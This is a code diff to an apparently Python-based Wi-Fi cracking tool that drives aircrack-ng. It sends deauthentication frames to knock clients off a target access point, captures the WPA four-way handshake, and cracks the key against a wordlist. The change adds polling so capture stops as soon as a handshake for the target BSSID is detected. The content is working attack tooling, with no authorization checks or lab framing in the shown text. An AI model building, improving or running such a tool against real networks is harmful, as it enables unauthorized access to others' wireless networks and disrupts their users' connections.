@@ -27,6 +27,8 @@ WordSource = str | Callable[[], Iterator[str]]
 logger = logging.getLogger(__name__)
 
 _DEAUTH_SETTLE_SECONDS = 5  # let airodump lock onto the AP before deauthing
+_CAPTURE_POLL_SECONDS = 5   # how often to check whether the handshake is in yet
+_HANDSHAKE_CHECK_TIMEOUT = 10  # cap the detector so a prompt can never hang us
 _KEY_FOUND = re.compile(r"KEY FOUND!\s*\[\s*(.*?)\s*\]")
 
 
@@ -41,12 +43,35 @@ def _deauth(bssid: str, iface: str, count: int) -> None:
                    check=False)
 
 
+def _has_handshake(output: str, bssid: str) -> bool:
+    """True if aircrack-ng's analysis names `bssid` on a line that reports a
+    handshake. Pure, so the parsing is tested without running aircrack-ng."""
+    needle = bssid.lower()
+    return any(needle in line.lower() and "handshake" in line.lower()
+               for line in output.splitlines())
+
+
+def _handshake_captured(cap: Path, bssid: str) -> bool:
+    """Whether `cap` already holds a usable WPA handshake for `bssid`, so capture
+    can stop early. Returns False (keep capturing) if the file is not there yet,
+    or if aircrack-ng is missing, errors, or stalls -- never blocks the capture."""
+    if not cap.exists():
+        return False
+    try:
+        proc = subprocess.run(["aircrack-ng", str(cap)], check=False,
+                              capture_output=True, text=True,
+                              timeout=_HANDSHAKE_CHECK_TIMEOUT)
+    except (FileNotFoundError, subprocess.SubprocessError):
+        return False
+    return _has_handshake(proc.stdout, bssid)
+
+
 def _capture_handshake(ap: AP, iface: str, seconds: int, deauth: int) -> Path:
-    """Capture ~`seconds` of traffic for one AP, optionally deauthing to force a
-    handshake. Returns the .cap path. Raises AircrackMissing if airodump-ng is
-    not installed."""
+    """Capture up to `seconds` of traffic for one AP, optionally deauthing to
+    force a handshake, and stop as soon as a usable handshake is seen. Returns
+    the .cap path. Raises AircrackMissing if airodump-ng is not installed."""
     cap_prefix = f"handshake_{ap.bssid.replace(':', '')}"
-    logger.info("Capturing %s (%s) ch%s for ~%ds",
+    logger.info("Capturing %s (%s) ch%s for up to %ds",
                 ap.essid, ap.bssid, ap.channel, seconds)
     try:
         dump = subprocess.Popen(
@@ -56,14 +81,26 @@ def _capture_handshake(ap: AP, iface: str, seconds: int, deauth: int) -> Path:
     except FileNotFoundError as exc:
         raise AircrackMissing("airodump-ng not found; install aircrack-ng") from exc
 
+    cap = Path(f"{cap_prefix}-01.cap")
     try:
         if deauth > 0:
             time.sleep(_DEAUTH_SETTLE_SECONDS)
             _deauth(ap.bssid, iface, deauth)
-        dump.wait(timeout=seconds)
-    except subprocess.TimeoutExpired:
-        dump.terminate()
-    return Path(f"{cap_prefix}-01.cap")
+        # Poll instead of blocking the full window: the moment the 4-way
+        # handshake lands we can stop, turning a 60s wait into a few seconds.
+        deadline = time.monotonic() + seconds
+        while time.monotonic() < deadline:
+            try:
+                dump.wait(timeout=_CAPTURE_POLL_SECONDS)
+                break  # airodump exited on its own
+            except subprocess.TimeoutExpired:
+                if _handshake_captured(cap, ap.bssid):
+                    logger.info("handshake captured; stopping capture early")
+                    break
+    finally:
+        if dump.poll() is None:
+            dump.terminate()
+    return cap
 
 
 def _crack(cap: Path, bssid: str, wordlist: str) -> str | None:
